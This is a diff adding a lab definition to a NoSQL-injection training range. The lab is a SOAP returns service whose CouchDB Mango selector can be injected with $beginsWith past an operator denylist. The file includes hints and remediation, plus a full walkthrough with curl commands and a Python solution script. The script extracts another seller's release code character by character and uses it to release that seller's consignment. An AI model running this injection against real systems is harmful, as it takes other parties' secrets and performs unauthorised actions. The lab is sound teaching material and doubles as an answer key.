@@ -1,0 +1,163 @@
+# SOAP-VH-04: Begins with. Lab data for the NoSQLi Range academy.
+id: SOAP-VH-04
+order: 59
+title: Begins with
+category: soap-api
+technique: engine
+api: soap
+api_entry: http://127.0.0.1:8680/soap/ReturnsService (WSDL /soap/ReturnsService?wsdl)
+difficulty: Very Hard
+engine: couchdb
+engine_version: CouchDB 3.5.3 (Mango)
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-184
+  - CWE-204
+summary: 'CheckListingSku maps a listing element to a CouchDB Mango selector. A denylist refuses the operators it knows and values over
+  32 characters, but not $beginsWith (CouchDB 3.4+). The answer is one bit: available or not.'
+scenario: Seller integrations check whether a SKU is still listed before a consignment return with CheckListingSku. ReleaseConsignment
+  releases consignment stock with the listing's 10-character release code. Northwind Pottery has stock on consignment; you are Copperleaf
+  Home's ERP integration.
+objective: Release Northwind Pottery's consignment stock with its release code.
+application:
+  feature: 'Partner returns service: CheckListingSku and ReleaseConsignment (CouchDB Mango)'
+  route: POST /soap/ReturnsService (CheckListingSku, ReleaseConsignment)
+  vulnerable_parameter: 'listing (SOAP Body): its fields and op attributes'
+  other_parameters:
+  - wsse:UsernameToken
+  query_context: 'Mango selector of POST /<db>/_find: { ...listing, type: "listing" }, after an operator denylist'
+  start: /developers
+query:
+  vulnerable: 'POST /nm2_sellerhub_soapvh04/_find {"selector": {"sku": "NWP-CON-02", "release_code": {"$beginsWith": "K7"}, "type":
+    "listing"}}'
+  secure: 'POST /<db>/_find {"selector": {"type": "listing", "sku": {"$eq": "NWP-CON-02"}}}   // one sku, nothing else'
+learning_objectives:
+- Identify the database from an error and look up the operators its version has.
+- Get past a denylist with an operator it does not know.
+- Turn an available/taken answer into a prefix oracle.
+prerequisites:
+- CDB-01 and SOAP-08 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: copperleaf-erp
+  password: Copperleaf-ERP-2026
+  role: ERP integration of seller S-1043 Copperleaf Home (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: ReleaseConsignment released Northwind's consignment with its release code.
+  evidence: The shop reports the listing it released; the validator compares it with Northwind's consignment.
+reset:
+  procedure: Rebuilds its CouchDB database nm2_sellerhub_soapvh04 with a new release code. Your progress is kept.
+  scope:
+  - couchdb
+secure_implementation:
+  reference: services/shop/src/features/soap-returns.js (region NM2:SOAP-VH-04 secure, listingTaken)
+  summary: The listing is matched by one sku, a string of the documented shape compared with $eq; no other field or operator reaches
+    the selector.
+code:
+  region: NM2:SOAP-VH-04
+  vulnerable: services/shop/src/vulnerable/soapvh04-begins-with.js
+  secure: services/shop/src/features/soap-returns.js
+source_to_sink:
+- 'Source: the listing element of CheckListingSku.'
+- 'Denylist: op values regex, where, ne, gt, gte, lt, lte, or, and, nor, not, in, nin, exists, elemMatch, all, size, mod; 32 characters.'
+- 'Sink: POST /<db>/_find with selector { ...X.toObject(listing), type: "listing" }.'
+- 'Observed: <available>false</available> when a listing matched; then ReleaseConsignment with the recovered code.'
+root_cause: A denylist of operators can only list the operators it knows of; the database added one, and any field of the listing could
+  be matched.
+remediation:
+- 'Allowlist: one field, a text value, $eq.'
+- Keep secrets such as release codes out of documents that partner queries can reach, or project them away.
+- Re-check filters when the database is upgraded.
+hints:
+- An unknown operator gets a fault with the database's own error. Which database, which version?
+- The denylist is long. CouchDB 3.4 added a string operator it does not mention.
+- <status>consignment</status><sku op="beginsWith">N</sku>, then <release_code op="beginsWith">…</release_code>.
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Define the soap helper from SOAP-VH-01 and use your ERP account. A SKU check answers one bit:'
+    code: |-
+      soap() {  # soap <operation> <body XML> [user] [password]: one SOAP 1.1 call to the returns service
+        curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' -H "SOAPAction: \"urn:nexamart2:returns:2021#$1\"" \
+          --data-binary "<soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Header><wsse:Security xmlns:wsse=\"http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd\"><wsse:UsernameToken><wsse:Username>${3:-swiftship}</wsse:Username><wsse:Password>${4:-Swiftship-2026}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header><soap:Body><$1 xmlns=\"urn:nexamart2:returns:2021\">$2</$1></soap:Body></soap:Envelope>" \
+          http://127.0.0.1:8680/soap/ReturnsService
+      }
+      soap CheckListingSku '<listing><sku>CPL-107</sku></listing>' copperleaf-erp Copperleaf-ERP-2026
+  - text: 'The listing''s fields are a Mango selector. Known operators are refused; an unknown one shows CouchDB''s error:'
+    code: |-
+      soap CheckListingSku '<listing><sku op="regex">^N</sku></listing>' copperleaf-erp Copperleaf-ERP-2026
+      soap CheckListingSku '<listing><sku op="like">N</sku></listing>' copperleaf-erp Copperleaf-ERP-2026
+  - text: '$beginsWith is not on the list. Find the consignment listing''s SKU, then its release code, one character at a time:'
+    code: |-
+      soap CheckListingSku '<listing><status>consignment</status><sku op="beginsWith">NWP</sku></listing>' copperleaf-erp Copperleaf-ERP-2026
+      <available>false</available>
+  - text: 'Send ReleaseConsignment with the SKU and the code. The consignment is released and the lab is solved; in the secure build
+      the listing takes one sku only. The complete solution script:'
+    code: |-
+      # SOAP-VH-04 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+      from xml.sax.saxutils import escape
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      RS = "urn:nexamart2:returns:2021"
+      WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def soap(op, body, header=None, ns=RS, path="/soap/ReturnsService", v12=False, user="copperleaf-erp", password="Copperleaf-ERP-2026"):
+          if header is None:
+              header = (f'<wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                        f'<wsse:Password>{password}</wsse:Password></wsse:UsernameToken></wsse:Security>')
+          env = "http://www.w3.org/2003/05/soap-envelope" if v12 else "http://schemas.xmlsoap.org/soap/envelope/"
+          xml = (f'<soap:Envelope xmlns:soap="{env}"><soap:Header>{header}</soap:Header>'
+                 f'<soap:Body><{op} xmlns="{ns}">{body}</{op}></soap:Body></soap:Envelope>')
+          if v12:
+              headers = {"Content-Type": f'application/soap+xml; charset=utf-8; action="{ns}#{op}"'}
+          else:
+              headers = {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{ns}#{op}"'}
+          return s.post(SHOP + path, data=xml.encode(), headers=headers)
+
+
+      def fault(r):
+          return "Fault>" in r.text
+
+
+      def taken(listing):  # CheckListingSku: available false means a listing matched the selector
+          r = soap("CheckListingSku", f"<listing>{listing}</listing>")
+          m = re.search(r"<available>(true|false)</available>", r.text)
+          if not m:
+              sys.exit("no answer: " + r.text[:300])
+          return m.group(1) == "false"
+
+
+      # 1. the denylist does not know $beginsWith (CouchDB 3.4+): find the consignment listing's SKU, one character at a time
+      CONSIGN = "<status>consignment</status>"
+      SKU_CHARS = "ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789-"
+      sku = ""
+      while not (sku and taken(f"{CONSIGN}<sku>{sku}</sku>")):
+          nxt = next((c for c in SKU_CHARS if taken(f'{CONSIGN}<sku op="beginsWith">{sku}{c}</sku>')), None)
+          if nxt is None:
+              sys.exit(f"no consignment SKU found after {sku!r}")
+          sku += nxt
+      # 2. the same for its release code
+      code = ""
+      while len(code) < 10:
+          nxt = next((c for c in A if taken(f'<sku>{sku}</sku><release_code op="beginsWith">{code}{c}</release_code>')), None)
+          if nxt is None:
+              sys.exit(f"release code not found after {code!r}")
+          code += nxt
+      r = soap("ReleaseConsignment", f"<sku>{sku}</sku><releaseCode>{code}</releaseCode>")
+      print(sku, code, r.status_code, r.text[:300])
+      if "<status>released</status>" not in r.text:
+          sys.exit("the release was refused")
+database_notes: $beginsWith (CouchDB 3.4+) matches a string prefix and can use an index. Mango ANDs the fields of a selector, so sku
+  and release_code together ask about one listing.
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-VH-04-vulnerable]
